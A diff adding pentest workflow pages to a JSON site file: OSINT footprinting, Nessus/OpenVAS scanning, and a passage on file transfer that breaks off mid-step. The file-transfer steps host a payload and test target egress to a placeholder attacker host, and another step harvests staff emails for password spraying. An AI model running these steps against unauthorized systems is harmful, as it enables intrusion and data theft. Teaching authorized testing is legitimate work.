@@ -4762,6 +4762,821 @@
    "commandCount": 17
   },
   {
+   "slug": "osint-recon",
+   "title": "OSINT & External Footprinting",
+   "navTitle": "",
+   "icon": "🌐",
+   "sector": "recon",
+   "group": "recon",
+   "groupLabel": "Recon & Enumeration",
+   "kind": "workflow",
+   "order": 30,
+   "reviewed": "2026-12-06",
+   "tags": [
+    "osint"
+   ],
+   "description": "external recon is the part of enumeration you can do before touching the target. Registration records, DNS, certificate logs and cloud indexes describe the organisation's real estate without sending a packet to its hosts. The output is a short, de-duplicated list of hosts and people you own the right to test — not a dump of everything with the company's name on it.",
+   "intro": [],
+   "sections": [
+    {
+     "id": "osint-recon-collect-passively",
+     "title": "Collect passively",
+     "rawTitle": "Collect passively",
+     "blocks": [
+      {
+       "type": "step",
+       "id": "osint-recon-01",
+       "n": "01",
+       "title": "Read the registration and DNS records",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "whois <DOMAIN> | grep -Ei \"registrar:|creation date:|expiry|updated date:|name server:\"\ndig <DOMAIN> NS +short\ndig <DOMAIN> MX +short\ndig <DOMAIN> TXT +short\ndig <DOMAIN> SOA +noall +answer\nwhois <TARGET_IP> | grep -Ei \"netrange|cidr|orgname|asnumber\""
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "the registrar and dates, authoritative name servers, mail providers, SPF/verification TXT records, and the netblock owner for the target IP.",
+        "decision": "TXT records name a cloud or SaaS provider → Step 04. The domain uses third-party mail → keep those hosts out of scope.",
+        "next": "Step 02.",
+        "mistake": "treating every MX or TXT host as target infrastructure. Google, Microsoft and Atlassian addresses are third parties.",
+        "evidence": "the registrar, name servers, SPF/verification strings, and the IP netblock owner."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "osint",
+       "tags": [
+        "osint"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "osint-recon-02",
+       "n": "02",
+       "title": "Harvest subdomains from passive sources",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "curl -sS \"https://crt.sh/?q=%25.<DOMAIN>&output=json\" \\\n  | jq -r '.[].name_value' | sed 's/\\*\\.//g' | sort -u > subdomains.txt\nsubfinder -d <DOMAIN> -silent >> subdomains.txt\nsort -u subdomains.txt -o subdomains.txt\nwc -l subdomains.txt"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "new hostnames from certificate transparency and passive DNS — dev, staging, vpn, git, jenkins, internal-looking names.",
+        "decision": "a host resolves → Step 03. Nothing new → try the web archive and search engines in Step 06 before active brute force.",
+        "next": "Step 03.",
+        "mistake": "skipping the wildcard entry `*.domain`. Strip it, or every later lookup confirms a host that does not exist.",
+        "evidence": "the source of each name (crt.sh, subfinder) and the final unique list."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "osint",
+       "tags": [
+        "osint"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "osint-recon-03",
+       "n": "03",
+       "title": "Resolve and separate owned from third-party",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "while read -r h; do host \"$h\" | grep \"has address\"; done < subdomains.txt | sort -u > resolved.txt\nawk '{print $4}' resolved.txt | sort -u > ips.txt\nwhile read -r ip; do echo \"== $ip\"; whois \"$ip\" | grep -Ei \"orgname|netrange\"; done < ips.txt"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "hosts that resolve into the target's own netblock versus a CDN or SaaS provider. The same IP appearing for many names is usually a shared front end.",
+        "decision": "in-scope host → add it to the target list and scan it (Nmap page). Third-party host → record it as out of scope.",
+        "next": "Step 04 for cloud, or the Nmap page for the in-scope hosts.",
+        "mistake": "scanning a CDN edge because a subdomain pointed at it. Confirm the netblock owner first.",
+        "evidence": "the host → IP → owner mapping and the in-scope shortlist."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "osint",
+       "tags": [
+        "osint"
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "osint-recon-expand-the-footprint",
+     "title": "Expand the footprint",
+     "rawTitle": "Expand the footprint",
+     "blocks": [
+      {
+       "type": "step",
+       "id": "osint-recon-04",
+       "n": "04",
+       "title": "Look for exposed cloud storage",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "curl -sS \"https://<DOMAIN>/\" \\\n  | grep -Eo \"https?://[A-Za-z0-9.\\-]+(amazonaws\\.com|blob\\.core\\.windows\\.net|storage\\.googleapis\\.com)\" | sort -u\naws s3 ls \"s3://<DOMAIN>-backup\" --no-sign-request\ncurl -sS \"https://<DOMAIN>-backup.s3.amazonaws.com/\" | head"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "a bucket name derived from the domain, a public listing, or a `AccessDenied` that still confirms the bucket exists. In a browser, search engines also index public buckets with `site:s3.amazonaws.com \"<DOMAIN>\"`.",
+        "decision": "listing works → record the exposed objects and their sensitivity. `AccessDenied` → the name is taken but private; note it and move on.",
+        "next": "Step 05.",
+        "mistake": "downloading everything in a public bucket. List a few objects, record the exposure, and stop; bulk copying is rarely necessary and easy to mis-handle.",
+        "evidence": "the bucket URL, the listing or denial response, and a sample of exposed object names."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "osint",
+       "tags": [
+        "osint"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "osint-recon-05",
+       "n": "05",
+       "title": "Harvest names and email patterns",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "theHarvester -d <DOMAIN> -b bing,duckduckgo -l 200 -f harvest\ncat harvest.json | jq -r '.emails[]?' | sort -u | head"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "a consistent email pattern (`first.last@`, `f.last@`, `first@`) and names that map to usernames. Public profiles confirm the pattern; do not scrape private data.",
+        "decision": "a pattern is clear → generate a small user list (Login Brute Forcing page). No pattern → use the names you found and test both common forms.",
+        "next": "authenticated testing or password spraying, once you have a login surface.",
+        "mistake": "building a huge user list from a guessed pattern and spraying it. A handful of verified names is safer and less noisy.",
+        "evidence": "the source of each name, the inferred pattern, and the resulting user list."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "osint",
+       "tags": [
+        "osint"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "osint-recon-06",
+       "n": "06",
+       "title": "Check archives and indexed pages",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "curl -sS \"http://web.archive.org/cdx/search/cdx?url=<DOMAIN>/*&output=json&collapse=urlkey&limit=200\" \\\n  | jq -r '.[1:][] | .[2]' | sort -u | head -50\ncurl -sS \"https://<DOMAIN>/robots.txt\"\ncurl -sS \"https://<DOMAIN>/.well-known/security.txt\""
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "old admin panels, backup files, API paths and parameters that no longer appear on the live site. Archived JavaScript often keeps endpoints that were later hidden.",
+        "decision": "an old path still resolves → add it to content discovery. It 404s → search the archive snapshot for the response body.",
+        "next": "the Directory & Virtual Host page or the HTTP page.",
+        "mistake": "trusting an archived URL as live. Always re-request it against the current target.",
+        "evidence": "the archive URL and snapshot date, plus the live status of anything you reuse."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "osint",
+       "tags": [
+        "osint"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "osint-recon-07",
+       "n": "07",
+       "title": "Automate the pipeline and record scope",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "mkdir -p recon/<DOMAIN>\nwhois <DOMAIN> > recon/<DOMAIN>/whois.txt\ndig <DOMAIN> ANY > recon/<DOMAIN>/dns.txt\nsubfinder -d <DOMAIN> -silent | sort -u > recon/<DOMAIN>/subdomains.txt\nwhile read -r h; do host \"$h\" | grep \"has address\"; done < recon/<DOMAIN>/subdomains.txt > recon/<DOMAIN>/resolved.txt"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "one directory per domain with raw output, so every later claim can be traced to a command.",
+        "decision": "the in-scope list is stable → move to active scanning. Still finding hosts → repeat the passive sources after a few days; certificate logs update continuously.",
+        "next": "Nmap and the Vulnerability Assessment page.",
+        "mistake": "mixing passive and active results in one file without labels. Keep the raw output and a separate, human-reviewed scope list.",
+        "evidence": "the recon directory, the scope list, and the date each source was queried."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "osint",
+       "tags": [
+        "osint"
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "osint-recon-decision-tree",
+     "title": "Decision tree",
+     "rawTitle": "Decision tree",
+     "blocks": [
+      {
+       "type": "table",
+       "headers": [
+        "Finding",
+        "Do this",
+        "Do not"
+       ],
+       "rows": [
+        [
+         "TXT reveals a SaaS provider",
+         "Note it, keep it out of scope (Step 01)",
+         "Scan the provider"
+        ],
+        [
+         "Certificate log shows new hosts",
+         "Resolve and classify (Step 03)",
+         "Scan every name blindly"
+        ],
+        [
+         "Host resolves to a CDN",
+         "Check the netblock owner (Step 03)",
+         "Assume it is the origin"
+        ],
+        [
+         "S3 bucket lists objects",
+         "Record the exposure (Step 04)",
+         "Download the whole bucket"
+        ],
+        [
+         "Email pattern is clear",
+         "Small verified user list (Step 05)",
+         "Spray a guessed pattern"
+        ],
+        [
+         "Archive shows an old path",
+         "Re-request it live (Step 06)",
+         "Report it as current"
+        ]
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "osint-recon-troubleshooting",
+     "title": "Troubleshooting",
+     "rawTitle": "Troubleshooting",
+     "blocks": [
+      {
+       "type": "table",
+       "headers": [
+        "Symptom",
+        "Cause",
+        "Fix"
+       ],
+       "rows": [
+        [
+         "`crt.sh` times out",
+         "Large result or rate limit",
+         "Query the apex without `%25.` and add `&limit=`"
+        ],
+        [
+         "Every subdomain resolves",
+         "Wildcard DNS",
+         "Strip `*.` and test a random name"
+        ],
+        [
+         "`whois` is rate limited",
+         "Too many queries",
+         "Space them out or use the RIR's web form"
+        ],
+        [
+         "`theHarvester` returns nothing",
+         "Source blocked or no index",
+         "Try another `-b` source, check the domain spelling"
+        ],
+        [
+         "Bucket returns `AccessDenied`",
+         "Name exists, private",
+         "Record it and stop"
+        ],
+        [
+         "Archived URL 404s",
+         "Snapshot only",
+         "Read the snapshot body for the old response"
+        ]
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "osint-recon-evidence",
+     "title": "Evidence",
+     "rawTitle": "Evidence",
+     "blocks": [
+      {
+       "type": "ul",
+       "items": [
+        "WHOIS and DNS output with the query date.",
+        "The subdomain list and each source it came from.",
+        "The host → IP → owner classification, with out-of-scope hosts marked.",
+        "Cloud buckets found and whether they listed, denied or did not exist.",
+        "Names/emails and the inferred pattern, with the source.",
+        "Archive URLs, snapshot dates, and live status."
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "osint-recon-references",
+     "title": "References",
+     "rawTitle": "References",
+     "blocks": [
+      {
+       "type": "ul",
+       "items": [
+        "`whois(1)`, `dig(1)`, `host(1)`.",
+        "crt.sh:",
+        "Subfinder:",
+        "theHarvester:",
+        "Wayback CDX API:"
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "osint-recon-verification-note",
+     "title": "Verification note",
+     "rawTitle": "Verification note",
+     "blocks": [
+      {
+       "type": "p",
+       "text": "Commands were adapted from the private lotus-vault field notes and checked against the locally installed `whois`, `dig`, `host`, `subfinder`, `theHarvester`, `jq` and `curl`. `amass`, `waybackurls` and the `aws` CLI are not installed here, so the page uses `subfinder`, the Wayback CDX API and a `curl` bucket check, with the `aws s3 ls` line kept as the documented alternative. No target was contacted, so every step is **Documented**. Passive sources can be stale or rate limited; scope classification is environment dependent."
+      }
+     ],
+     "tables": []
+    }
+   ],
+   "stepCount": 7,
+   "commandCount": 7
+  },
+  {
+   "slug": "vulnerability-assessment",
+   "title": "Vulnerability Assessment — Nessus & OpenVAS",
+   "navTitle": "",
+   "icon": "🩺",
+   "sector": "recon",
+   "group": "recon",
+   "groupLabel": "Recon & Enumeration",
+   "kind": "workflow",
+   "order": 40,
+   "reviewed": "2026-12-06",
+   "tags": [
+    "vulnscan"
+   ],
+   "description": "a scanner produces suspects, not findings. Nessus and OpenVAS are good at coverage and terrible at context: they flag a banner, a missing patch, or a version string and leave you to prove whether it is reachable, exploitable and worth reporting. Run them with scope and credentials, then validate every high before it reaches the report.",
+   "intro": [],
+   "sections": [
+    {
+     "id": "vulnerability-assessment-prepare-the-scan",
+     "title": "Prepare the scan",
+     "rawTitle": "Prepare the scan",
+     "blocks": [
+      {
+       "type": "step",
+       "id": "vulnerability-assessment-01",
+       "n": "01",
+       "title": "Define scope, credentials and the question",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "text",
+         "code": "Scope:        <TARGET_IP> and the named hosts only\nMode:         unauthenticated first, authenticated second\nCredentials:  <USERNAME> / <PASSWORD>, or a dedicated scan account\nSafe checks:  enabled (no DoS plugins)\nOutput:       one scan per host group, named <ENGAGEMENT>-<date>"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "a written scope line, a scan account with just enough rights, and the question the scan must answer (missing patches, weak config, exposed service).",
+        "decision": "the target is a single exam box → an unauthenticated scan is enough and faster. A domain or many hosts → authenticate and use a host inventory.",
+        "next": "Step 02.",
+        "mistake": "scanning a whole subnet because it is reachable. Scope is a written list, not a routing table.",
+        "evidence": "the scope line, the credential owner, and the scan profile chosen."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "vulnscan",
+       "tags": [
+        "vulnscan"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "vulnerability-assessment-02",
+       "n": "02",
+       "title": "Install and start the scanner",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "# Nessus: download the Debian package and activation code from Tenable first\nsudo dpkg -i Nessus-<VERSION>-debian10_amd64.deb\nsudo systemctl enable --now nessusd\nsystemctl status nessusd --no-pager | head\nss -tulnp | grep 8834\ncurl -k -sS -I \"https://127.0.0.1:8834\" | head -3\n\n# OpenVAS / GVM alternative\nsudo apt update && sudo apt install -y gvm openvas\nsudo gvm-setup\nsudo gvm-check-setup\nsudo gvm-start\nss -tulnp | grep -E \"8080|9392\""
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "`nessusd` active on TCP 8834, or the Greenbone services on 8080/9392. The first start compiles plugins and can take several minutes.",
+        "decision": "the web UI answers → Step 03. The service exits → read `journalctl -u nessusd` or `gvm-check-setup` before retrying.",
+        "next": "Step 03.",
+        "mistake": "launching a scan while plugins are still compiling. Wait for the feed update to finish or the scan starts with an empty plugin set.",
+        "evidence": "the package version, the service status, and the listening port."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "vulnscan",
+       "tags": [
+        "vulnscan"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "vulnerability-assessment-03",
+       "n": "03",
+       "title": "Configure the scan",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "text",
+         "code": "Nessus:   New Scan -> Basic Network Scan\n          Targets: <TARGET_IP>\n          Port scan: all ports (or the discovered range)\n          Assessment: safe checks on\n          Credentials: SSH / SMB where you have them\n          Plugins: default families, add \"Service Detection\"\n\nOpenVAS:  Scans -> Tasks -> New Task\n          Scan Config: Full and fast / Host Discovery\n          Targets: <TARGET_IP>\n          Credentials: SSH or SMB, per host\n          Alive test: Scan Config Default"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "the target list exactly matching scope, safe checks on, and a credential that the scanner can actually use.",
+        "decision": "the scan is read-only and safe → launch it. You need proof of a DoS-class bug → do not get it from a scanner; test it deliberately in a lab window.",
+        "next": "Step 04.",
+        "mistake": "enabling every plugin family on a fragile target. Safe checks first; aggressive plugins only with permission and a maintenance window.",
+        "evidence": "a screenshot or export of the task settings and the target list."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "vulnscan",
+       "tags": [
+        "vulnscan"
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "vulnerability-assessment-run-and-read",
+     "title": "Run and read",
+     "rawTitle": "Run and read",
+     "blocks": [
+      {
+       "type": "step",
+       "id": "vulnerability-assessment-04",
+       "n": "04",
+       "title": "Launch and monitor",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "# Nessus REST API: list and launch a scan\ncurl -k -sS -H \"X-ApiKeys: accessKey=YOUR_ACCESS_KEY; secretKey=YOUR_SECRET_KEY\" \\\n  \"https://127.0.0.1:8834/scans\" | jq '.scans[] | {id, name, status}'\ncurl -k -sS -X POST -H \"X-ApiKeys: accessKey=YOUR_ACCESS_KEY; secretKey=YOUR_SECRET_KEY\" \\\n  \"https://127.0.0.1:8834/scans/1/launch\""
+        },
+        {
+         "lang": "bash",
+         "code": "# OpenVAS status from the CLI\nsudo -u _gvm gvmd --get-tasks\nps aux | grep -E \"openvas|ospd\" | grep -v grep"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "the scan moving from `running` to `completed`, and progress that advances rather than stalls at 0 %.",
+        "decision": "completed → Step 05. Stalled → the target is dropping probes; check reachability and the alive test before restarting.",
+        "next": "Step 05.",
+        "mistake": "closing the browser and assuming the scan stopped. The daemon keeps running; check the task status, not the tab.",
+        "evidence": "the scan id, start/end time, plugin feed version, and status."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "vulnscan",
+       "tags": [
+        "vulnscan"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "vulnerability-assessment-05",
+       "n": "05",
+       "title": "Read the output and validate the highs",
+       "priority": "Advanced",
+       "priorityRaw": "Advanced",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "curl -k -sS -H \"X-ApiKeys: accessKey=YOUR_ACCESS_KEY; secretKey=YOUR_SECRET_KEY\" \\\n  \"https://127.0.0.1:8834/scans/1\" | jq '.vulnerabilities[] | {plugin_name, severity, count}'\ncurl -sS -I \"http://<TARGET_IP>/\"\nnmap -sV -p<TARGET_PORT> <TARGET_IP>"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "the plugin's evidence (banner, response, file version), the port and service it relates to, and whether the reported version is actually the one running.",
+        "decision": "the evidence reproduces → confirm the CVE and move to exploitation. Version mismatch or a generic banner → mark it a false positive and say why.",
+        "next": "the exploit page for the confirmed issue, or Step 06 to prioritize.",
+        "mistake": "copying the scanner's severity into the report without reproducing the finding. A `Critical` on an unreachable port is noise.",
+        "evidence": "the plugin id, its output, the manual reproduction, and the verdict."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "vulnscan",
+       "tags": [
+        "vulnscan"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "vulnerability-assessment-06",
+       "n": "06",
+       "title": "Prioritize by exploitability, not the score alone",
+       "priority": "Advanced",
+       "priorityRaw": "Advanced",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "text",
+         "code": "CVSS:Base 9.8 (network, no auth, no interaction)  -> patch first\nCVSS:Base 7.5 but requires a valid account        -> after credential access\nCVSS:Base 5.3, internet-facing, known exploit     -> still urgent\nCVSS:Base 9.8, local only, no session             -> later"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "the gap between the base score and the real path: authentication required, a non-default port, a compensating control, or an exploit that is already public.",
+        "decision": "reachable + exploitable → top of the list. High score but unreachable → note the dependency and keep it below the proven path.",
+        "next": "Step 07.",
+        "mistake": "sorting only by CVSS. Context (exposure, credentials, chain) decides what you actually do first.",
+        "evidence": "a short table of finding, CVSS, exposure, exploit status and decision."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "vulnscan",
+       "tags": [
+        "vulnscan"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "vulnerability-assessment-07",
+       "n": "07",
+       "title": "Export and report",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "# Nessus: export the scan (UI) or via API\ncurl -k -sS -X POST -H \"X-ApiKeys: accessKey=YOUR_ACCESS_KEY; secretKey=YOUR_SECRET_KEY\" \\\n  -H \"Content-Type: application/json\" \\\n  -d '{\"format\":\"csv\"}' \"https://127.0.0.1:8834/scans/1/export\"\n# OpenVAS: export from the report page, or via gvm-cli\ngvm-cli --gmp-username admin --gmp-password '<PASSWORD>' socket \\\n  --socketpath /run/gvmd/gvmd.sock --xml \"<get_reports report_id='1' format_id='c402cc3e-b531-11e1-9163-0aa7bc3f7b2b'/>\""
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "one export per scan with the plugin feed date, plus a report table that separates confirmed issues from scanner-only suspects.",
+        "decision": "the report is written → attach the raw export as an appendix. Findings remain unvalidated → label them \"scanner-reported, unverified\".",
+        "next": "exploitation or remediation, depending on the engagement.",
+        "mistake": "shipping the raw scanner PDF as the report. It is an appendix, not an assessment.",
+        "evidence": "the export file, feed/plugin version, and the confirmed-versus-suspect table."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "vulnscan",
+       "tags": [
+        "vulnscan"
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "vulnerability-assessment-decision-tree",
+     "title": "Decision tree",
+     "rawTitle": "Decision tree",
+     "blocks": [
+      {
+       "type": "table",
+       "headers": [
+        "Finding",
+        "Do this",
+        "Do not"
+       ],
+       "rows": [
+        [
+         "Scanner reports a critical",
+         "Reproduce it manually (Step 05)",
+         "Report it unverified"
+        ],
+        [
+         "Version does not match",
+         "Treat as false positive",
+         "Chase the CVE anyway"
+        ],
+        [
+         "High score, needs auth",
+         "Queue after credential access (Step 06)",
+         "Put it first blindly"
+        ],
+        [
+         "Scan stalls at 0 %",
+         "Check reachability and alive test",
+         "Restart repeatedly"
+        ],
+        [
+         "Credentialed scan fails",
+         "Wrong key or privilege",
+         "Assume the host is clean"
+        ],
+        [
+         "Report is due",
+         "Export raw + validated table (Step 07)",
+         "Submit the scanner PDF"
+        ]
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "vulnerability-assessment-troubleshooting",
+     "title": "Troubleshooting",
+     "rawTitle": "Troubleshooting",
+     "blocks": [
+      {
+       "type": "table",
+       "headers": [
+        "Symptom",
+        "Cause",
+        "Fix"
+       ],
+       "rows": [
+        [
+         "Nessus UI not reachable",
+         "Service not started or port blocked",
+         "`systemctl status nessusd`, check 8834"
+        ],
+        [
+         "Plugins missing",
+         "Feed not updated",
+         "Wait for compilation, then rescan"
+        ],
+        [
+         "`gvm-check-setup` fails",
+         "Feed or PostgreSQL issue",
+         "Follow its suggested fix, then `gvm-setup`"
+        ],
+        [
+         "Scan is very slow",
+         "All ports, many plugins",
+         "Narrow the range, safe checks only"
+        ],
+        [
+         "Credentialed scan unauthenticated",
+         "Bad key or sudo rights",
+         "Test the credential by hand first"
+        ],
+        [
+         "Everything is critical",
+         "Generic banner plugins",
+         "Validate before prioritizing"
+        ]
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "vulnerability-assessment-evidence",
+     "title": "Evidence",
+     "rawTitle": "Evidence",
+     "blocks": [
+      {
+       "type": "ul",
+       "items": [
+        "Scope, scan profile, credential owner, and feed/plugin date.",
+        "The task settings and the raw exported report.",
+        "For each confirmed finding: plugin id, output, manual reproduction, CVE.",
+        "The CVSS/exposure/exploitability table and the decision.",
+        "False positives with the reason they were rejected."
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "vulnerability-assessment-references",
+     "title": "References",
+     "rawTitle": "References",
+     "blocks": [
+      {
+       "type": "ul",
+       "items": [
+        "Nessus documentation:",
+        "Nessus API:",
+        "Greenbone/GVM:",
+        "FIRST CVSS:",
+        "NVD:"
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "vulnerability-assessment-verification-note",
+     "title": "Verification note",
+     "rawTitle": "Verification note",
+     "blocks": [
+      {
+       "type": "p",
+       "text": "Commands were adapted from the private lotus-vault field notes and checked against the locally installed `curl`, `jq`, `nmap` and the `openvas` scanner package. Nessus is not installed here; the page names the official package and the REST endpoints rather than pinning a version. No target was scanned, so every step is **Documented**. Plugin IDs, ports, UI paths and feed versions are environment dependent; Step 05 is **Advanced** because it touches the target."
+      }
+     ],
+     "tables": []
+    }
+   ],
+   "stepCount": 7,
+   "commandCount": 8
+  },
+  {
    "id": "4011e51238b581df8e65eb2517720af2",
    "slug": "ftp",
    "title": "FTP — Complete Command Reference",
@@ -20815,6 +21630,426 @@
    "commandCount": 9
   },
   {
+   "slug": "file-transfer",
+   "title": "File Transfer — Serve, Pull & Verify",
+   "navTitle": "",
+   "icon": "📦",
+   "sector": "exploitation",
+   "group": "exploitation",
+   "groupLabel": "Exploitation & Payloads",
+   "kind": "workflow",
+   "order": 40,
+   "reviewed": "2026-12-06",
+   "tags": [
+    "transfer"
+   ],
+   "description": "getting a tool onto the target is a channel problem before it is a download problem. Find what the target can reach, serve over the protocol that survives the egress rule, and use a binary the host already trusts. Then verify the bytes arrived intact, because a truncated enumeration script looks exactly like a host with nothing to find.",
+   "intro": [],
+   "sections": [
+    {
+     "id": "file-transfer-choose-the-channel",
+     "title": "Choose the channel",
+     "rawTitle": "Choose the channel",
+     "blocks": [
+      {
+       "type": "step",
+       "id": "file-transfer-01",
+       "n": "01",
+       "title": "Test what the target can reach",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "either",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "# from Kali: host the payload and watch for the callback\npython3 -m http.server <LOCAL_PORT>\n# on the target (or through the shell): test egress ports\nnc -zv <ATTACKER_IP> 21 22 80 443 445 5985 8000\ncurl -sS -o /dev/null -w \"%{http_code}\\n\" \"http://<ATTACKER_IP>:<LOCAL_PORT>/\""
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "at least one outbound port that connects. HTTP/HTTPS usually survive; 445 and 5985 depend on the network's egress policy.",
+        "decision": "80/443 reachable → Step 02. Only 445 → Step 05. Nothing outbound → use a target-side interpreter to reach an allowed host, or fall back to a bind channel.",
+        "next": "Step 02.",
+        "mistake": "starting a server on a port the target cannot reach, then blaming the payload. Test the channel first.",
+        "evidence": "the reachable port, the server log line, and the target's response."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "transfer",
+       "tags": [
+        "transfer"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "file-transfer-02",
+       "n": "02",
+       "title": "Serve over HTTP and HTTPS",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "cd <PATH>\npython3 -m http.server <LOCAL_PORT> --bind 0.0.0.0\n# TLS when plaintext HTTP is inspected or blocked\nopenssl req -x509 -newkey rsa:2048 -nodes -keyout key.pem -out cert.pem -days 1 -subj \"/CN=<ATTACKER_IP>\"\npython3 -m uploadserver <LOCAL_PORT> --server-certificate cert.pem"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "a `GET /<BINARY>` line on the server, and the file appearing on the target. The upload server reverses the direction when you need to pull loot back.",
+        "decision": "download works → Step 03 (Windows) or Step 04 (Linux). TLS errors → use `-k` on the client or import the certificate; do not disable verification on a real engagement without recording it.",
+        "next": "Step 03 or 04.",
+        "mistake": "serving from the wrong directory. `http.server` uses the current working directory; `cd` first or the 404 is genuine.",
+        "evidence": "the server's request log, the client command, and the saved file."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "transfer",
+       "tags": [
+        "transfer"
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "file-transfer-pull-from-the-target",
+     "title": "Pull from the target",
+     "rawTitle": "Pull from the target",
+     "blocks": [
+      {
+       "type": "step",
+       "id": "file-transfer-03",
+       "n": "03",
+       "title": "Use native Windows binaries",
+       "priority": "Advanced",
+       "priorityRaw": "Advanced",
+       "runOn": "target",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bat",
